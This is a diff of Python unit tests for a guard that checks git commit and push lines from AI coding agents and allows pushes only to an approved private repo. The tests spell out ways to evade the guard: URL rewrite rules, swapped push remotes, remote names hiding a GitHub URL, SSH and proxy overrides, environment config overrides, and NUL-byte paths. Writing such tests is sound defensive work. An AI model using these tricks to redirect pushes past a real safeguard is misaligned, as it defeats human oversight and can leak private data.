+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        git = ["git", "-C", str(b), "config"]
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        c = f'git -C {b} commit -m {TERM}'
+        url = f'git -C {b} push https://github.com/owner/private-notes HEAD:{TERM}'
+        # A branch whose remote is `.` pushes locally: still resolved.
+        subprocess.run(git + ["branch.main.remote", "."], check=True)
+        bare_push = f'{c} && git -C {b} push'
+        self.assertAllowed(self.guard(bare_push))
+        # A default push remote that is not one of b's remotes.
+        subprocess.run(git + ["branch.main.pushRemote", "elsewhere"], check=True)
+        self.assertBlocked(self.guard(bare_push))
+        subprocess.run(git + ["--unset", "branch.main.pushRemote"], check=True)
+        subprocess.run(git + ["branch.main.remote", "elsewhere"], check=True)
+        self.assertBlocked(self.guard(bare_push))
+        subprocess.run(git + ["--unset", "branch.main.remote"], check=True)
+        # A remote helper reads the URL its own way.
+        for cmd in (p, c):
+            with self.subTest(cmd=cmd):
+                self.assertAllowed(self.guard(cmd))
+        subprocess.run(git + ["remote.r0.vcs", "x"], check=True)
+        for cmd in (p, c):
+            with self.subTest(cmd=cmd, vcs=True):
+                self.assertBlocked(self.guard(cmd))
+        subprocess.run(git + ["--unset", "remote.r0.vcs"], check=True)
+        # A rewrite rule may send a URL destination elsewhere.
+        self.assertAllowed(self.guard(url))
+        subprocess.run(git + ["url./srv/x.pushInsteadOf", "https://example.com/"],
+                       check=True)
+        self.assertBlocked(self.guard(url))
+        self.assertAllowed(self.guard(p))
+        subprocess.run(git + ["--remove-section", "url./srv/x"], check=True)
+        self.assertAllowed(self.guard(url))
+        subprocess.run(git + ["url./srv/x.insteadOf", "https://example.com/"],
+                       check=True)
+        self.assertBlocked(self.guard(url))
+        # A commit needs a remote whose every URL is a GitHub form.
+        odd = self.repo(self.root / "odd", "git@github.com:owner/private-notes.git",
+                        "/srv/elsewhere.git")
+        self.assertBlocked(self.guard(f'git -C {odd} commit -m {TERM}'))
+
+    def test_strict_remote_names_and_transport_config(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        # A remote name with a space or tab: `git remote -v` then shows the
+        # GitHub URL inside the name and the real URL after it.
+        for sep in (" ", "\t"):
+            with self.subTest(sep=repr(sep)):
+                b = self.repo(self.root / f"named{ord(sep)}")
+                subprocess.run(["git", "-C", str(b), "config",
+                                f"remote.x{sep}https://github.com/owner/private-notes.url",
+                                "/srv/elsewhere.git"], check=True)
+                self.assertBlocked(self.guard(f'git -C {b} push x HEAD:{TERM}'))
+                self.assertBlocked(self.guard(f'git -C {b} commit -m {TERM}'))
+        # A default push remote whose value has a space in it.
+        c = self.repo(self.root / "dflt", "git@github.com:owner/private-notes.git")
+        git = ["git", "-C", str(c), "config"]
+        subprocess.run(git + ["remote.x https://github.com/owner/private-notes.url",
+                              "/srv/elsewhere.git"], check=True)
+        line = f'git -C {c} commit -m {TERM} && git -C {c} push'
+        self.assertBlocked(self.guard(line))
+        subprocess.run(git + ["--remove-section",
+                              "remote.x https://github.com/owner/private-notes"], check=True)
+        subprocess.run(git + ["remote.https://github.com/owner/private-notes.url",
+                              "git@github.com:owner/private-notes.git"], check=True)
+        subprocess.run(git + ["remote.pushDefault",
+                              "x https://github.com/owner/private-notes"], check=True)
+        self.assertBlocked(self.guard(line))
+        # Config that changes how a push reaches its host.
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        self.assertAllowed(self.guard(p))
+        for key in ("core.sshCommand", "core.gitProxy", "http.proxy",
+                    "http.https://github.com/.sslVerify", "remote.r0.proxy"):
+            with self.subTest(key=key):
+                subprocess.run(["git", "-C", str(b), "config", key, "x"], check=True)
+                self.assertBlocked(self.guard(p))
+                subprocess.run(["git", "-C", str(b), "config", "--unset", key],
+                               check=True)
+
+    def test_the_strict_lookups_do_not_read_git_config_from_the_environment(self):
+        # GIT_CONFIG replaces the file `git config` reads but not the config
+        # a push obeys. If the lookups saw it, GIT_CONFIG=/dev/null would
+        # read every set key below as unset and resolve each line.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        env = dict(self.env, GIT_CONFIG="/dev/null")
+        git = ["git", "-C", str(b), "config"]
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        url = f'git -C {b} push https://github.com/owner/private-notes HEAD:{TERM}'
+        bare_push = f'git -C {b} commit -m {TERM} && git -C {b} push'
+        for key, value, cmd in (
+            ("branch.main.pushRemote", "elsewhere", bare_push),
+            ("push.recurseSubmodules", "on-demand", p),
+            ("core.sshCommand", "x", p),
+            ("url./srv/x.insteadOf", "https://example.com/", url),
+        ):
+            with self.subTest(key=key):
+                subprocess.run(git + [key, value], check=True)
+                r = self.guard(cmd, env=env)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+                subprocess.run(git + ["--unset", key], check=True)
+        self.assertAllowed(self.guard(p, env=env))
+
+    def test_the_strict_form_is_for_claude_code_and_fails_closed(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        line = f'git -C {b} commit -m {TERM}'
+        self.assertAllowed(self.guard(line))
+        # Antigravity's shell may not parse the line as bash does.
+        self.assertEqual(self.agy_guard(line, cwd=self.cwd).get("decision"), "deny")
+        # realpath raises on a NUL: the walk and base decide, not fail-open.
+        self.assertBlocked(self.guard(f"git -C '{b}\0' push r0 {TERM}"))
+
+    def test_the_strict_form_never_blocks_a_line_the_walk_and_base_allow(self):
+        # git follows the symlink, so this commit reaches public. The walk
+        # reads notes/link/.. as notes, and from a permitted cwd allows it;
+        # the strict form reads public and so does not decide the line.
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        public = self.repo(self.root / "public", "https://github.com/owner/public.git")
+        (public / "sub").mkdir()
+        (notes / "link").symlink_to(public / "sub")
+        self.assertAllowed(self.guard(
+            f'git -C {notes}/link/.. commit -m "{TERM}"', cwd=notes))
 
     def test_a_directory_that_cannot_be_resolved_is_an_unknown_repo(self):
         self.repo(self.cwd, "git@github.com:owner/private-notes.git")
